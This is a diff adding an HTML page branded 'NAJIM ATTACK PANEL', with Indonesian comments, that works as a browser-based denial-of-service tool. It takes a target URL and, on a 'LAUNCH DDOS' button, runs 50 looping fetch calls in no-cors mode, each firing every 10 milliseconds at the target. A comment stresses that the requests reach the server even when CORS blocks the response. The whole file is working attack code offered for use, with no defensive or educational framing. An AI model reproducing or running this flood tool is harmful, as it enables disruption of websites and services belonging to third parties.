@@ -1,0 +1,131 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>NAJIM ATTACK PANEL | KEVIN V5</title>
+    
+    <style>
+        * { box-sizing: border-box; }
+        body { 
+            background-color: #050505; 
+            color: #00ff00; 
+            font-family: 'Courier New', Courier, monospace; 
+            display: flex; 
+            flex-direction: column; 
+            align-items: center; 
+            justify-content: center; 
+            height: 100vh; 
+            margin: 0; 
+            overflow: hidden;
+        }
+        .container {
+            border: 2px solid #00ff00;
+            padding: 30px;
+            background: rgba(0, 255, 0, 0.05);
+            box-shadow: 0 0 20px #00ff00;
+            border-radius: 10px;
+            text-align: center;
+            width: 90%;
+            max-width: 500px;
+        }
+        h1 { font-size: 1.5rem; text-shadow: 2px 2px #ff0000; }
+        input {
+            width: 100%;
+            padding: 12px;
+            margin: 20px 0;
+            background: #111;
+            border: 1px solid #00ff00;
+            color: #00ff00;
+            outline: none;
+            text-align: center;
+        }
+        .btns { display: flex; gap: 10px; }
+        button {
+            flex: 1;
+            padding: 15px;
+            font-weight: bold;
+            cursor: pointer;
+            border: none;
+            transition: 0.3s;
+        }
+        .launch { background: #00ff00; color: #000; }
+        .launch:hover { background: #00cc00; box-shadow: 0 0 15px #00ff00; }
+        .stop { background: #ff0000; color: #fff; }
+        .stop:hover { background: #cc0000; box-shadow: 0 0 15px #ff0000; }
+        #status { margin-top: 20px; font-size: 0.9rem; color: #ff0000; }
+        .logs {
+            margin-top: 15px;
+            font-size: 0.7rem;
+            height: 80px;
+            overflow-y: hidden;
+            border-top: 1px solid #333;
+            padding-top: 10px;
+            color: #888;
+        }
+    </style>
+</head>
+<body>
+
+    <div class="container">
+        <h1>😈 NAJIM ATTACK PANEL 😈</h1>
+        <p style="font-size: 0.8rem;">TARGET DISCRIMINATOR - KEVIN SYSTEM</p>
+        
+        <input type="text" id="targetURL" placeholder="https://target-website.com">
+        
+        <div class="btns">
+            <button class="launch" onclick="startEngine()">LAUNCH DDOS</button>
+            <button class="stop" onclick="stopEngine()">ABORT</button>
+        </div>
+
+        <div id="status">STATUS: STANDBY...</div>
+        <div class="logs" id="logs">Waiting for command from Kaltim...</div>
+    </div>
+
+    <script>
+        let isAttacking = false;
+        let logs = document.getElementById('logs');
+        let statusText = document.getElementById('status');
+
+        function startEngine() {
+            let url = document.getElementById('targetURL').value;
+            if (!url) return alert("Masukkan URL Target, Najim!");
+
+            isAttacking = true;
+            statusText.innerText = "STATUS: ATTACKING " + url;
+            statusText.style.color = "#00ff00";
+            
+            // Loop serangan (Simulasi Layer 7 Flood via Browser)
+            function flood() {
+                if (!isAttacking) return;
+                
+                // Mengirimkan request palsu (fetch) ke target
+                // Catatan: Browser mungkin memblock CORS, tapi request tetap sampai ke server target
+                fetch(url, { mode: 'no-cors' }).then(() => {
+                    let log = document.createElement('div');
+                    log.innerText = "> Request sent to " + url + " [SUCCESS]";
+                    logs.prepend(log);
+                }).catch(() => {
+                    let log = document.createElement('div');
+                    log.innerText = "> Packet dropped but continuing...";
+                    logs.prepend(log);
+                });
+
+                setTimeout(flood, 10); // Kecepatan serangan (10ms)
+            }
+
+            for(let i=0; i<50; i++) { // Menjalankan 50 thread sekaligus
+                flood();
+            }
+        }
+
+        function stopEngine() {
+            isAttacking = false;
+            statusText.innerText = "STATUS: ABORTED";
+            statusText.style.color = "#ff0000";
+            logs.innerText = "Attack terminated by Najim.";
+        }
+    </script>
+
+</body>
+</html>
